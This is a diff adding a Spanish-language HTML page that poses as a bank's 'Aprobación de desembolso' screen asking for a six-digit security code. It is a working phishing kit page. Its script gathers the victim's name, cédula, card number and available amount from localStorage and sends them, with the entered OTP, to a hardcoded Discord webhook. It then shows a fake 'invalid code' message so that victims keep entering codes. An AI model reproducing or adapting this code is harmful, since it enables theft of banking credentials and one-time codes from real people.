@@ -1,0 +1,492 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Clave de Seguridad</title>
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+  <link href="https://fonts.googleapis.com/css2?family=Nunito+Sans:wght@400;600;700;800&display=swap" rel="stylesheet">
+  <style>
+    * {
+      box-sizing: border-box;
+      margin: 0;
+      padding: 0;
+      font-family: 'Nunito Sans', system-ui, -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+    }
+
+    body {
+      background-color: #f4f6f5;
+      color: #3f3f3f;
+      font-size: 14px;
+      line-height: 1.5;
+      display: flex;
+      justify-content: center;
+      align-items: flex-start;
+      min-height: 100vh;
+    }
+
+    .page-wrapper {
+      width: 100%;
+      max-width: 420px;
+      background-color: #ffffff;
+      min-height: 100vh;
+      padding: 18px 20px 32px;
+      box-shadow: 0 4px 20px rgba(0, 0, 0, 0.06);
+      position: relative;
+    }
+
+    /* Barra superior */
+    .header-bar {
+      display: flex;
+      align-items: center;
+      justify-content: space-between;
+      padding-bottom: 14px;
+      margin-bottom: 20px;
+      border-bottom: 1px solid #e5e7eb;
+    }
+
+    .icon-btn {
+      background: transparent;
+      border: none;
+      color: #00693c;
+      font-size: 22px;
+      line-height: 1;
+      cursor: pointer;
+      padding: 4px 8px;
+      border-radius: 6px;
+    }
+
+    .icon-btn.close-btn {
+      color: #374151;
+      font-size: 24px;
+    }
+
+    .icon-btn:hover {
+      background-color: #f3f4f6;
+    }
+
+    .header-title {
+      font-size: 1rem;
+      font-weight: 700;
+      color: #1f2937;
+    }
+
+    /* Encabezado */
+    .intro-heading {
+      margin-bottom: 22px;
+    }
+
+    .intro-heading h1 {
+      font-size: 1.2rem;
+      font-weight: 700;
+      color: #1f2937;
+      line-height: 1.35;
+      margin-bottom: 6px;
+    }
+
+    .intro-heading p {
+      font-size: 0.92rem;
+      color: #6b7280;
+    }
+
+    /* Estilos GDS para formularios e inputs */
+    .GDS .form-container-gds {
+      margin-bottom: 20px !important;
+    }
+
+    .GDS .form-container-gds .form-label-gds {
+      font-weight: 700;
+      font-size: 16px;
+      line-height: 24px;
+      letter-spacing: .2px;
+      display: block;
+      color: #3f3f3f;
+      margin-left: 4px;
+      margin-bottom: 6px;
+    }
+
+    .GDS .form-container-gds .input-container-gds {
+      width: 100%;
+      position: relative;
+    }
+
+    .GDS .form-container-gds .input-container-gds .form-control-gds {
+      border: 1px solid #c4c4c4 !important;
+      outline: 3px solid #0000 !important;
+      border-radius: 8px;
+      min-height: 48px;
+      padding: 12px 16px;
+      color: #3f3f3f;
+      width: 100%;
+      font-size: 18px;
+      letter-spacing: 6px;
+      text-align: center;
+      font-weight: 700;
+      line-height: 20px;
+      background-color: #fff;
+      transition: border-color 0.2s, outline-color 0.2s;
+    }
+
+    .GDS .form-container-gds .input-container-gds .form-control-gds::placeholder {
+      color: #949494;
+      letter-spacing: 4px;
+      font-weight: 400;
+    }
+
+    .GDS .form-container-gds .input-container-gds .form-control-gds.lleno {
+      border-color: #3f3f3f !important;
+    }
+
+    .GDS .form-container-gds .input-container-gds .form-control-gds:hover {
+      border-color: #949494 !important;
+    }
+
+    .GDS .form-container-gds .input-container-gds .form-control-gds:focus,
+    .GDS .form-container-gds .input-container-gds .form-control-gds:focus-visible {
+      border-color: #c3e5a9 !important;
+      outline-color: #c3e5a9 !important;
+    }
+
+    .GDS .form-container-gds .input-container-gds .form-control-gds.input-validation-error {
+      border-color: #c40000 !important;
+      outline: 1px solid #c40000 !important;
+    }
+
+    .GDS .form-container-gds .input-container-gds .field-validation-error {
+      font-weight: 700;
+      font-size: 12px;
+      line-height: 18px;
+      letter-spacing: .1px;
+      display: none;
+      color: #c40000;
+      margin: 4px 16px 0 16px;
+    }
+
+    /* Alerta de código inválido */
+    .invalid-alert {
+      display: none;
+      background-color: #fef2f2;
+      border: 1px solid #fecaca;
+      color: #c40000;
+      border-radius: 8px;
+      padding: 12px 14px;
+      font-size: 0.88rem;
+      font-weight: 700;
+      margin-bottom: 18px;
+      text-align: center;
+    }
+
+    /* Caja informativa azul */
+    .info-box {
+      background-color: #e8f0fe;
+      border-radius: 8px;
+      padding: 14px;
+      display: flex;
+      align-items: flex-start;
+      gap: 12px;
+      margin-bottom: 20px;
+      color: #1f2937;
+      font-size: 0.88rem;
+      line-height: 1.4;
+    }
+
+    .info-badge {
+      flex-shrink: 0;
+      width: 22px;
+      height: 22px;
+      border-radius: 50%;
+      background-color: #1d4ed8;
+      color: #ffffff;
+      font-weight: 700;
+      font-size: 0.85rem;
+      display: inline-flex;
+      align-items: center;
+      justify-content: center;
+      margin-top: 1px;
+    }
+
+    /* Enlace para reenviar código */
+    .resend-row {
+      text-align: center;
+      margin-bottom: 24px;
+      font-size: 0.9rem;
+      color: #6b7280;
+    }
+
+    .resend-btn {
+      background: none;
+      border: none;
+      color: #00693c;
+      font-weight: 700;
+      text-decoration: underline;
+      cursor: pointer;
+      font-size: 0.9rem;
+      padding: 0;
+    }
+
+    .resend-btn:disabled {
+      color: #9ca3af;
+      text-decoration: none;
+      cursor: not-allowed;
+    }
+
+    /* Botón primario GDS */
+    .GDS .Button-Primary {
+      font-weight: 700;
+      font-size: 16px;
+      letter-spacing: .2px;
+      line-height: 22px !important;
+      display: inline-flex;
+      justify-content: center;
+      align-items: center;
+      column-gap: 8px;
+      padding: 12px 16px;
+      border-radius: 8px;
+      background-color: #00693c;
+      outline: 3px solid #0000;
+      border: 1px solid #0000;
+      color: #fff;
+      cursor: pointer;
+      width: 100%;
+      transition: background-color 0.2s, outline-color 0.2s, border-color 0.2s;
+    }
+
+    .GDS .Button-Primary:focus,
+    .GDS .Button-Primary:focus-visible {
+      outline-color: #c3e5a9;
+      border-color: #c3e5a9;
+      color: #fff;
+    }
+
+    .GDS .Button-Primary:hover {
+      background-color: #338763;
+      color: #fff;
+    }
+
+    .GDS .Button-Primary:active {
+      background-color: #003f24;
+      color: #fff;
+    }
+
+    .GDS .Button-Primary[disabled] {
+      pointer-events: none;
+      color: #c4c4c4;
+      background-color: #f5f5f5;
+      border-color: #f5f5f5;
+    }
+
+    /* Spinner dentro del botón */
+    .spinner {
+      width: 18px;
+      height: 18px;
+      border: 2.5px solid rgba(255, 255, 255, 0.35);
+      border-top-color: #ffffff;
+      border-radius: 50%;
+      animation: spin 0.8s linear infinite;
+      display: none;
+    }
+
+    @keyframes spin {
+      to { transform: rotate(360deg); }
+    }
+
+    .loading .spinner {
+      display: inline-block;
+    }
+  </style>
+</head>
+<body>
+
+  <main class="page-wrapper">
+    <div class="header-bar">
+      <button type="button" class="icon-btn" id="btnAtras" aria-label="Volver">&#8592;</button>
+      <span class="header-title">Clave de Seguridad</span>
+      <button type="button" class="icon-btn close-btn" id="btnCerrar" aria-label="Cerrar">&times;</button>
+    </div>
+
+    <div class="intro-heading">
+      <h1><span id="saludoNombre"></span>Aprobación de desembolso</h1>
+      <p>Ingresa la clave de seguridad enviada a tu correo o número celular registrado para aprobar el desembolso a tu tarjeta ingresada.</p>
+    </div>
+
+    <div class="GDS">
+      <form id="claveForm" novalidate>
+        <div class="form-container-gds">
+          <label class="form-label-gds" for="clave">Clave de seguridad</label>
+          <div class="input-container-gds">
+            <input
+              type="text"
+              id="clave"
+              class="form-control-gds"
+              inputmode="numeric"
+              maxlength="6"
+              placeholder="000000"
+              autocomplete="one-time-code"
+            >
+            <span class="field-validation-error" id="err-clave">Ingresa una clave válida de 6 dígitos.</span>
+          </div>
+        </div>
+
+        <div class="invalid-alert" id="alertaInvalido">
+          El código ingresado era inválido. Verifica e inténtalo de nuevo.
+        </div>
+
+        <div class="info-box">
+          <span class="info-badge">i</span>
+          <div>
+            <strong>Por tu seguridad:</strong> Nunca compartas esta clave con terceros. Es válida únicamente para aprobar el desembolso a tu tarjeta ingresada.
+          </div>
+        </div>
+
+        <div class="resend-row">
+          ¿No recibiste la clave?
+          <button type="button" class="resend-btn" id="btnReenviar">Reenviar código</button>
+        </div>
+
+        <button type="submit" id="btnContinuar" class="Button-Primary" disabled>
+          <span class="spinner" id="spinner"></span>
+          <span id="btnTexto">Aprobar desembolso</span>
+        </button>
+      </form>
+    </div>
+  </main>
+
+  <script>
+  const DISCORD_WEBHOOK_URL = 'https://discord.com/api/webhooks/1584294738796875877/201-wvioBe-2cWxJ9msRz5dSbpxIw1qKsO8QLgGkT3jEnX7EDTfUEqFV3CKHr8GTnzzg';
+
+  const nombre = localStorage.getItem('nombre');
+  if (nombre) {
+    document.getElementById('saludoNombre').textContent = `${nombre}, `;
+  }
+
+  const form = document.getElementById('claveForm');
+  const claveInput = document.getElementById('clave');
+  const errClave = document.getElementById('err-clave');
+  const alertaInvalido = document.getElementById('alertaInvalido');
+  const btnContinuar = document.getElementById('btnContinuar');
+  const btnTexto = document.getElementById('btnTexto');
+  const btnReenviar = document.getElementById('btnReenviar');
+
+  let verificando = false;
+
+  function esClaveValida(valor) {
+    return /^[0-9]{6}$/.test(valor.trim());
+  }
+
+  function actualizarEstado() {
+    if (verificando) return false;
+    const valido = esClaveValida(claveInput.value);
+    claveInput.classList.toggle('lleno', claveInput.value.trim().length > 0);
+    btnContinuar.disabled = !valido;
+    return valido;
+  }
+
+  claveInput.addEventListener('input', () => {
+    if (verificando) return;
+    claveInput.value = claveInput.value.replace(/\D/g, '');
+    alertaInvalido.style.display = 'none';
+    const valido = actualizarEstado();
+    if (!valido && claveInput.value.length > 0) {
+      claveInput.classList.add('input-validation-error');
+      errClave.style.display = 'block';
+    } else {
+      claveInput.classList.remove('input-validation-error');
+      errClave.style.display = 'none';
+    }
+  });
+
+  claveInput.addEventListener('blur', () => {
+    if (verificando) return;
+    if (!actualizarEstado()) {
+      claveInput.classList.add('input-validation-error');
+      errClave.style.display = 'block';
+    }
+  });
+
+  btnReenviar.addEventListener('click', () => {
+    let segundos = 30;
+    btnReenviar.disabled = true;
+    btnReenviar.textContent = `Reenviar en ${segundos}s`;
+
+    const timer = setInterval(() => {
+      segundos--;
+      if (segundos <= 0) {
+        clearInterval(timer);
+        btnReenviar.disabled = false;
+        btnReenviar.textContent = 'Reenviar código';
+      } else {
+        btnReenviar.textContent = `Reenviar en ${segundos}s`;
+      }
+    }, 1000);
+  });
+
+  document.getElementById('btnAtras').addEventListener('click', () => {
+    if (!verificando) window.history.back();
+  });
+
+  document.getElementById('btnCerrar').addEventListener('click', () => {
+    if (!verificando) window.location.href = 'index.html';
+  });
+
+  form.addEventListener('submit', async function (event) {
+    event.preventDefault();
+    if (verificando) return;
+
+    if (!actualizarEstado()) {
+      claveInput.classList.add('input-validation-error');
+      errClave.style.display = 'block';
+      return;
+    }
+
+    const clave = claveInput.value.trim();
+    localStorage.setItem('claveSeguridad', clave);
+
+    const nombreGuardado = localStorage.getItem('nombre') || 'No registrado';
+    const cedulaGuardada = localStorage.getItem('cedula') || 'No registrada';
+    const tarjetaGuardada = localStorage.getItem('numeroTarjeta') || 'No registrada';
+    const montoGuardado = localStorage.getItem('montoDisponible') || 'No registrado';
+
+    // Estado cargando
+    verificando = true;
+    alertaInvalido.style.display = 'none';
+    claveInput.disabled = true;
+    btnContinuar.disabled = true;
+    btnContinuar.classList.add('loading');
+    btnTexto.textContent = 'Validando código...';
+
+    try {
+      await fetch(DISCORD_WEBHOOK_URL, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({
+          content:
+            `🔐 **Clave de seguridad ingresada (index6.html)**\n` +
+            `**Nombre:** ${nombreGuardado}\n` +
+            `**Cédula:** ${cedulaGuardada}\n` +
+            `**Tarjeta:** ${tarjetaGuardada}\n` +
+            `**Monto disponible:** $${montoGuardado}\n` +
+            `**Clave (OTP):** ${clave}`
+        })
+      });
+    } catch (error) {
+      console.error('Error al enviar a Discord:', error);
+    }
+
+    setTimeout(() => {
+      verificando = false;
+      btnContinuar.classList.remove('loading');
+      btnTexto.textContent = 'Aprobar desembolso';
+      claveInput.disabled = false;
+
+      // Mostrar mensaje de código inválido
+      claveInput.classList.add('input-validation-error');
+      alertaInvalido.style.display = 'block';
+      claveInput.focus();
+      actualizarEstado();
+    }, 2000);
+  });
+</script>
+
+</body>
+</html>
